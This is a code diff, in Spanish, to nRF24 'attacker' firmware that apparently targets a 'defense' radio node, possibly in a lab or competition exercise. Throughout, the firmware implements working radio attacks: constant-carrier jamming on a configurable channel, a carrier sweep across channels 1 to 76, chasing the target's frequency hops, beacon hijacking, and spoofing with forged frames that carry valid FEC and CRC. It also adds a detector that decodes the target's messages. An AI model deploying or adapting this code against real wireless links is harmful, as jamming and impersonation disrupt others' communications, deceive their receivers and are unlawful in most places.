@@ -16,7 +16,11 @@ static const uint8_t PIN_B1 = 15;
 
 RF24 radio(PIN_CE, PIN_CSN);
 static const byte PIPE[6] = "NODO1";     // direccion de la defensa (trx_node DIRECCION)
-static const uint8_t CANALES[] = {5, 15, 25, 35, 45, 55, 65, 75, 76};  // 76: canal actual de la defensa
+// Canales elegibles desde la GUI/serial: 'L5,15,76\n' fija la lista del
+// modo 3 y 'C76\n' fija el canal del modo 4 (bloqueo). Defecto: 76.
+static uint8_t canalesEsp[16] = {5, 15, 25, 35, 45, 55, 65, 75, 76};
+static uint8_t nCanalesEsp = 9;
+static uint8_t canalBloqueo = 76;
 
 // Trama 'M' v2 de la defensa (communication-node/trx_node/trx_node.ino +
 // fec.h): el conejo ahora se forja como una trama valida que el receptor
@@ -56,6 +60,52 @@ static void fec_encode(const uint8_t *in, int in_len, uint8_t *out) {
     }
   }
   if (bits_pending > 0) out[out_pos] = (uint8_t)(accumulator << (8 - bits_pending));
+}
+
+// Inverso de fec_encode: solo para leer (detectar) lo que manda la defensa.
+typedef struct {
+  uint8_t data;
+  uint8_t corrected;
+} hamming_result_t;
+static hamming_result_t hamming_decode_nibble(uint8_t code) {
+  uint8_t c1 = (code >> 6) & 1, c2 = (code >> 5) & 1, c3 = (code >> 4) & 1;
+  uint8_t c4 = (code >> 3) & 1, c5 = (code >> 2) & 1, c6 = (code >> 1) & 1;
+  uint8_t c7 = code & 1;
+  uint8_t s1 = c1 ^ c3 ^ c5 ^ c7, s2 = c2 ^ c3 ^ c6 ^ c7, s3 = c4 ^ c5 ^ c6 ^ c7;
+  uint8_t pos = s1 | (s2 << 1) | (s3 << 2);
+  hamming_result_t r;
+  r.corrected = pos != 0 ? 1 : 0;
+  if (r.corrected) {
+    code ^= (uint8_t)(1 << (7 - pos));
+    c3 = (code >> 4) & 1;
+    c5 = (code >> 2) & 1;
+    c6 = (code >> 1) & 1;
+    c7 = code & 1;
+  }
+  r.data = (uint8_t)((c3 << 3) | (c5 << 2) | (c6 << 1) | c7);
+  return r;
+}
+static int fec_decode(const uint8_t *in, int in_len, uint8_t *out, uint32_t *corrected_bits) {
+  if (in_len % 7 != 0) return -1;
+  int out_pos = 0, nibble_bits = 0;
+  uint8_t nibble = 0;
+  uint32_t fixed = 0;
+  for (int cw = 0; cw < in_len * 8 / 7; cw++) {
+    uint8_t code = 0;
+    for (int b = 0; b < 7; b++) {
+      int index = cw * 7 + b;
+      code = (uint8_t)((code << 1) | ((in[index / 8] >> (7 - index % 8)) & 1));
+    }
+    hamming_result_t r = hamming_decode_nibble(code);
+    fixed += r.corrected;
+    nibble = (uint8_t)((nibble << 4) | r.data);
+    if (++nibble_bits == 2) {
+      out[out_pos++] = nibble;
+      nibble_bits = 0;
+    }
+  }
+  if (corrected_bits) *corrected_bits = fixed;
+  return out_pos;
 }
 
 
@@ -132,47 +182,144 @@ static void portadora() {
 }
 
 static void canales_especificos() {
+  // Multi: barrido secuencial 1..76 de a un canal por paso (150 ms),
+  // no la lista de saltos: el display muestra el canal actual.
   static unsigned long ultimoPaso = 0;
-  static uint8_t idx = 0, canal = CANALES[0];
+  static uint8_t canal = 1;
   unsigned long ahora = millis();
-  if (ahora - ultimoPaso >= 1000) {
+  if (ahora - ultimoPaso >= 150) {
     ultimoPaso = ahora;
-    canal = CANALES[idx % (sizeof(CANALES) / sizeof(CANALES[0]))];
-    idx++;
     canalActual = canal;
     Serial.printf("canal especifico %u\n", canal);
     radio.startConstCarrier(RF24_PA_MAX, canal);
+    canal = canal >= 76 ? 1 : canal + 1;
   }
-  mostrar_canal(canal);
+  mostrar_canal(canalActual == 255 ? canal : canalActual);
 }
 
-// Modo 4: escaneo rapido de su tabla (60 ms por canal). Al oir una trama
-// valida se FIJA en ese canal: 800 ms de portadora (bloqueo) + 200 ms de
-// escucha (robo) por ciclo. Si deja de oir 15 s, vuelve a escanear.
-// Modo 4: portadora fija solo en el canal 76. Se reafirma cada 250 ms (si
-// un brownout desconfigura el nRF, vuelve solo) y el punto del display
-// parpadea como indicador.
+// Detector intercalado compartido por los modos de ataque (1,2,3,4,5,7):
+// rebanadas de 3 ms de escucha cada 6 ms, canales 1..76 en orden aleatorio
+// (permutacion sin repetir, nueva mezcla por pasada). Devuelve true si
+// este ciclo es escucha (el modo no ataca).
+// Solo informa ([DETECT]): nunca cambia el canal de ataque del modo.
+// Sin powerDown/powerUp entre rebanadas (costaria ~5 ms): sale de la
+// portadora con CE + registro por SPI directo, y stopListening deja la
+// radio en TX, lista para writeFast/startConstCarrier al volver.
+static bool detEscuchando = false, detRecienSalido = false;
+static bool detector_rebanada() {
+  static uint8_t canalEscucha = 1, ultimoReportado = 255;
+  static uint8_t perm[76];        // permutacion 1..76: orden al azar sin repetir
+  static uint8_t permIdx = 76;    // fuerza la primera mezcla
+  static uint32_t rngState = 0;
+  static bool configurado = false;
+  if ((millis() % 6) < 3) {
+    if (!detEscuchando) {
+      detEscuchando = true;
+      ultimoReportado = 255;
+      if (permIdx >= 76) {  // nueva pasada: mezclar 1..76 (xorshift, semilla por millis)
+        if (!rngState) rngState = millis() ^ 0x9E3779B9UL ^ (uint32_t)analogRead(0);
+        for (uint8_t i = 0; i < 76; i++) perm[i] = i + 1;
+        for (int i = 75; i > 0; i--) {
+          rngState ^= rngState << 13;
+          rngState ^= rngState >> 17;
+          rngState ^= rngState << 5;
+          uint8_t j = rngState % (i + 1);
+          uint8_t t = perm[i];
+          perm[i] = perm[j];
+          perm[j] = t;
+        }
+        permIdx = 0;
+      }
+      canalEscucha = perm[permIdx++];
+      radio.ce(LOW);
+      SPI.beginTransaction(SPISettings(1000000, MSBFIRST, SPI_MODE0));
+      digitalWrite(PIN_CSN, LOW);
+      SPI.transfer(0x06);
+      uint8_t rfSetup = SPI.transfer(0xFF);
+      digitalWrite(PIN_CSN, HIGH);
+      digitalWrite(PIN_CSN, LOW);
+      SPI.transfer(0x26);
+      SPI.transfer(rfSetup & ~0x90);
+      digitalWrite(PIN_CSN, HIGH);
+      SPI.endTransaction();
+      if (!configurado) {
+        configurado = true;
+        radio.setCRCLength(RF24_CRC_16);
+        radio.setAutoAck(false);
+        radio.openReadingPipe(1, PIPE);
+      }
+      radio.flush_rx();
+      radio.setChannel(canalEscucha);
+      radio.startListening();
+    }
+    if (radio.available()) {
+      uint8_t frame[FRAME_SIZE];
+      radio.read(frame, FRAME_SIZE);
+      if (frame[0] == PROTOCOL_VERSION && frame[2] == SYNC_ID && canalEscucha != ultimoReportado) {
+        ultimoReportado = canalEscucha;
+        Serial.printf("[DETECT] canal %u tipo %c seq %u\n", canalEscucha, frame[3], frame[1]);
+        if (frame[3] == 'M' && frame[4] == FEC_OUT) {
+          uint8_t dec[FEC_IN];
+          uint32_t fixed = 0;
+          if (fec_decode(&frame[5], FEC_OUT, dec, &fixed) >= 0 && dec[0] <= 11) {
+            char txt[12] = {0};
+            memcpy(txt, &dec[1], dec[0]);
+            Serial.printf("[DETECT] texto: %s\n", txt);
+          }
+        }
+      }
+    }
+    return true;
+  }
+  if (detEscuchando) {
+    detEscuchando = false;
+    detRecienSalido = true;
+    radio.stopListening();
+    radio.flush_rx();
+  }
+  return false;
+}
+
+// Modo 4: portadora fija en canalBloqueo (defecto 76, elegible por serial
+// 'C<n>') + detector pasivo intercalado: rebanadas de 3 ms de escucha cada
+// 6 ms saltando de canal en canal (1..76 secuencial, uno por rebanada) y reporta por
+// serial en que canal oye tramas validas ([DETECT]). Parece simultaneo
+// con el bloqueo sin serlo: la portadora se pausa en cada rebanada.
+// Solo informa: jamas cambia canalBloqueo. El display muestra el bloqueado.
 static void bloqueo_escucha() {
   static unsigned long ultimoRefuerzo = 0;
   if (!bloqIniciado) {
     bloqIniciado = true;
     radio.stopConstCarrier();
     radio.powerUp();
+    radio.setCRCLength(RF24_CRC_16);
     radio.setAutoAck(false);
     radio.setDataRate(RF24_250KBPS);
     radio.setPALevel(RF24_PA_MAX);
     radio.openWritingPipe(PIPE);
+    radio.openReadingPipe(1, PIPE);
     radio.stopListening();
     estabaPortadora = true;  // al salir a conejo hay que rearmar (CW->TX)
-    Serial.println("[BLOQUEO] portadora fija en canal 76");
-  }
-  if (millis() - ultimoRefuerzo >= 5000) {
+    Serial.printf("[BLOQUEO] portadora fija en canal %u (+detector intercalado)\n", canalBloqueo);
+    radio.startConstCarrier(RF24_PA_MAX, canalBloqueo);
     ultimoRefuerzo = millis();
-    radio.startConstCarrier(RF24_PA_MAX, 76);
   }
-  // Muestra el canal que bloquea (76) con el punto parpadeando de actividad.
-  aplicar_patron(SEG_PINES, DIGITOS[7]);
-  aplicar_patron(SEG_PINES2, DIGITOS[6] | ((millis() / 500) & 1));
+  if (detector_rebanada()) {
+    // rebanada de escucha: la portadora queda en pausa este ciclo
+  } else {
+    if (detRecienSalido) {
+      detRecienSalido = false;
+      radio.startConstCarrier(RF24_PA_MAX, canalBloqueo);
+      ultimoRefuerzo = millis();
+    }
+    if (millis() - ultimoRefuerzo >= 5000) {
+      ultimoRefuerzo = millis();
+      radio.startConstCarrier(RF24_PA_MAX, canalBloqueo);
+    }
+  }
+  uint8_t v = canalBloqueo % 100;  // dos displays: el canal que bloquea (0-99)
+  aplicar_patron(SEG_PINES, DIGITOS[v / 10]);
+  aplicar_patron(SEG_PINES2, DIGITOS[v % 10] | ((millis() / 500) & 1));
 }
 
 // Modo 5: persigue el salto. Escucha en toda su secuencia hasta oir una trama
@@ -223,6 +370,11 @@ static void perseguir() {
     mostrar_canal(hop_table[scanIdx]);
     return;
   }
+  if (detector_rebanada()) {  // ya sincronizado: intercalar deteccion con la persecucion
+    mostrar_canal(hop_table[((millis() - ancla) / 250) % hop_count]);
+    return;
+  }
+  if (detRecienSalido) { detRecienSalido = false; idxP = 255; }
   uint8_t idx = ((millis() - ancla) / 250) % hop_count;
   if (idx != idxP) {
     idxP = idx;
@@ -231,34 +383,22 @@ static void perseguir() {
   mostrar_canal(hop_table[idx]);
 }
 
-// Modo 6: pinta un conejo en el espectro. Cada columna es un canal (base 20)
-// y cada fila un instante: portadora encendida = pixel. Requiere un SDR o
-// analizador de espectro en cascada para verlo; el patron se verifica aqui
-// imprimiendolo en ASCII por el puerto.
-static const uint8_t CONEJO_IMG[12][16] = {
-    {0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0},
-    {0,0,0,0,1,1,0,0,0,0,1,1,0,0,0,0},
-    {0,0,0,1,1,1,0,0,0,1,1,1,1,0,0,0},
-    {0,0,0,1,1,1,0,0,0,1,1,1,1,0,0,0},
-    {0,0,0,1,1,1,1,1,1,1,1,1,0,0,0,0},
-    {0,0,1,1,1,1,1,1,1,1,1,1,1,1,0,0},
-    {0,0,1,1,0,1,1,1,1,1,1,0,1,1,0,0},
-    {0,0,1,1,1,1,1,1,1,1,1,1,1,1,0,0},
-    {0,0,0,1,1,1,1,1,1,1,1,1,0,0,0,0},
-    {0,0,0,0,1,1,1,1,1,1,1,1,0,0,0,0},
-    {0,0,0,0,1,1,0,0,0,0,1,1,0,0,0,0},
-    {0,0,0,0,1,0,0,0,0,0,0,1,0,0,0,0},
-};
+// Modo 6: dibuja la foto del conejo en el espectro, pixel a pixel: cada
+// columna es un canal (0..99) y cada fila un instante; portadora en el
+// canal del pixel = punto marcado en la cascada de un SDR/analizador.
+// Retuniza en cada pixel encendido (si no, la racha quedaria en un solo
+// canal). El patron se verifica imprimiendolo en ASCII por el puerto.
+#include "conejo_img.h"  // CONEJO_IMG[60]: 60 filas de 100 chars ('#'/'.')
 static void dibujar_conejo() {
-  const uint8_t canalBase = 20, pixelMs = 25;
+  const uint8_t canalBase = 0, pixelMs = 8;
   bool encendido = false;
-  for (uint8_t fila = 0; fila < 12; fila++) {
-    for (uint8_t col = 0; col < 16; col++) {
-      bool on = CONEJO_IMG[fila][col];
-      if (on && !encendido) {
+  for (uint8_t fila = 0; fila < 60; fila++) {
+    for (uint8_t col = 0; col < 100; col++) {
+      bool on = CONEJO_IMG[fila][col] == '#';
+      if (on) {
         radio.startConstCarrier(RF24_PA_MAX, canalBase + col);
         encendido = true;
-      } else if (!on && encendido) {
+      } else if (encendido) {
         radio.stopConstCarrier();
         encendido = false;
       }
@@ -293,6 +433,11 @@ static void secuestro() {
     radio.stopListening();
     enPortadora = false;
     Serial.printf("[SECUESTRO] forzando su indice %u (canal %u)\n", objetivo, canalObj);
+  }
+  if (detector_rebanada()) { mostrar_canal(canalObj); return; }
+  if (detRecienSalido) {
+    detRecienSalido = false;
+    if (enPortadora) { enPortadora = false; ultimoRefuerzo = 0; }  // fuerza reponer la portadora
   }
   bool faseBalizas = (millis() - inicio) % 6000 < 2000;
   if (faseBalizas) {
@@ -333,13 +478,54 @@ static void fijar_modo(Modo m) {
   if (m == M_BLOQUEO) bloqIniciado = false;
   if (m == M_PERSIGUE) persigIniciado = false;
   if (m == M_SECUESTRO) secuesIniciado = false;
-  Serial.printf("MODO %s\n", m == M_PORTADORA ? "portadora" : m == M_CONEJO ? "conejo" : m == M_CANALES ? "canales especificos" : m == M_BLOQUEO ? "bloqueo fijo 76" : m == M_PERSIGUE ? "persiguiendo su salto" : m == M_DIBUJO ? "dibujando el conejo" : m == M_SECUESTRO ? "secuestro de baliza" : "radio apagada");
+  Serial.printf("MODO %s\n", m == M_PORTADORA ? "portadora" : m == M_CONEJO ? "suplantacion" : m == M_CANALES ? "multi" : m == M_BLOQUEO ? "bloqueo fijo 76" : m == M_PERSIGUE ? "persiguiendo su salto" : m == M_DIBUJO ? "dibujando el conejo" : m == M_SECUESTRO ? "secuestro de baliza" : "radio apagada");
+}
+
+static void aplicar_config(char tipo, const String& buf) {
+  if (tipo == 'C') {  // C<n>\n : canal de bloqueo del modo 4
+    canalBloqueo = (uint8_t)constrain(buf.toInt(), 0, 124);
+    Serial.printf("[CONFIG] canal bloqueo = %u\n", canalBloqueo);
+    if (modo == M_BLOQUEO) bloqIniciado = false;  // reaplica al instante
+    return;
+  }
+  if (tipo == 'L') {  // L<n,n,...>\n : lista del modo 3 (max 16, 0-124)
+    uint8_t tmp[16];
+    uint8_t n = 0;
+    int desde = 0;
+    for (int i = 0; i <= (int)buf.length() && n < 16; i++) {
+      if (i == (int)buf.length() || buf[i] == ',') {
+        if (i > desde) tmp[n++] = (uint8_t)constrain(buf.substring(desde, i).toInt(), 0, 124);
+        desde = i + 1;
+      }
+    }
+    if (n == 0) return;
+    memcpy(canalesEsp, tmp, n);
+    nCanalesEsp = n;
+    Serial.print("[CONFIG] canales modo 3 =");
+    for (uint8_t i = 0; i < n; i++) Serial.printf(" %u", canalesEsp[i]);
+    Serial.println();
+  }
 }
 
 static void revisar_selector() {
+  static char cfgTipo = 0;  // 0 = comandos de un char; 'C'/'L' = leyendo config
+  static String cfgBuf;
   while (Serial.available() > 0) {
     char c = (char)Serial.read();
-    if (c == '1') fijar_modo(M_PORTADORA);
+    if (cfgTipo) {
+      if (c == '\n' || c == '\r') {
+        aplicar_config(cfgTipo, cfgBuf);
+        cfgTipo = 0;
+        cfgBuf = "";
+      } else if ((c >= '0' && c <= '9') || c == ',') {
+        cfgBuf += c;
+      }
+      continue;
+    }
+    if (c == 'C' || c == 'L') {
+      cfgTipo = c;
+      cfgBuf = "";
+    } else if (c == '1') fijar_modo(M_PORTADORA);
     else if (c == '2') fijar_modo(M_CONEJO);
     else if (c == '3') fijar_modo(M_CANALES);
     else if (c == '4') fijar_modo(M_BLOQUEO);
@@ -370,8 +556,8 @@ static void inyectar() {
     ultimoIdx = idx;
     radio.setChannel(canal);
   }
-  // Trama 'M' valida (version/SYNC_ID/FEC/CRC): la defensa la entrega
-  // como mensaje; sin esto, el texto plano ni siquiera se recibia.
+  // Suplantacion: trama 'M' valida (version/SYNC_ID/FEC/CRC) con el texto
+  // "conejo"; la defensa la acepta y entrega como mensaje del par.
   static uint8_t seq = 0;
   uint8_t payload[FEC_IN] = {0};
   payload[0] = 6;
@@ -386,8 +572,8 @@ static void inyectar() {
   frame[26] = crc8(&frame[5], FEC_OUT);
   radio.writeFast(frame, FRAME_SIZE);
   bool ok = radio.txStandBy(250);
-  display_bits(0b10011100);  // C = conejo
-  Serial.printf("inyecta en canal %u: %s\n", canal,
+  display_bits(0b10110110);  // S = suplantacion (a c d f g)
+  Serial.printf("[SUPLANT] inyecta en canal %u: %s\n", canal,
                 ok ? "transmitido" : "fallo TX/timeout");
 }
 
@@ -453,17 +639,24 @@ void setup() {
   Serial.printf("regs STATUS=0x%02X CONFIG=0x%02X RF=0x%02X CH=%02X FIFO=0x%02X\n",
                 leerReg(0x07), leerReg(0x00), leerReg(0x06), leerReg(0x05), leerReg(0x17));
   SPI.endTransaction();
-  Serial.println("atacante listo: 1=portadora 2=conejo 3=canales 4=bloqueo+escucha (o boton B1)");
+  Serial.println("atacante listo: 1=portadora 2=suplantacion 3=canales 4=bloqueo+escucha (o boton B1)");
 }
 
 void loop() {
   revisar_selector();
   if (modo == M_PORTADORA) {
+    if (detector_rebanada()) { estabaPortadora = true; return; }
+    if (detRecienSalido) { detRecienSalido = false; canalActual = 255; }
     portadora();
     estabaPortadora = true;
     return;
   }
   if (modo == M_CANALES) {
+    if (detector_rebanada()) { estabaPortadora = true; return; }
+    if (detRecienSalido) {
+      detRecienSalido = false;
+      radio.startConstCarrier(RF24_PA_MAX, canalActual == 255 ? 1 : canalActual);
+    }
     canales_especificos();
     estabaPortadora = true;  // hay portadora activa: hay que rearmar al salir
     return;
@@ -498,11 +691,10 @@ void loop() {
     static bool mostrado = false;
     if (!mostrado) {  // el mapa ASCII una sola vez para verificar el patron
       mostrado = true;
-      for (uint8_t f = 0; f < 12; f++) {
-        for (uint8_t c = 0; c < 16; c++) Serial.print(CONEJO_IMG[f][c] ? '#' : '.');
-        Serial.println();
+        for (uint8_t f = 0; f < 60; f++) {
+        Serial.println(CONEJO_IMG[f]);
       }
-      Serial.println("[DIBUJO] conejo pintado en canales 20-35, 25 ms por pixel");
+      Serial.println("[DIBUJO] conejo pintado en canales 0-99, 8 ms por pixel");
     }
     delay(1000);
     return;
@@ -524,5 +716,7 @@ void loop() {
     canalActual = 255;
     Serial.println("radio rearmada");
   }
+  if (detector_rebanada()) return;
+  if (detRecienSalido) detRecienSalido = false;  // stopListening ya dejo la radio en TX
   inyectar();
 }
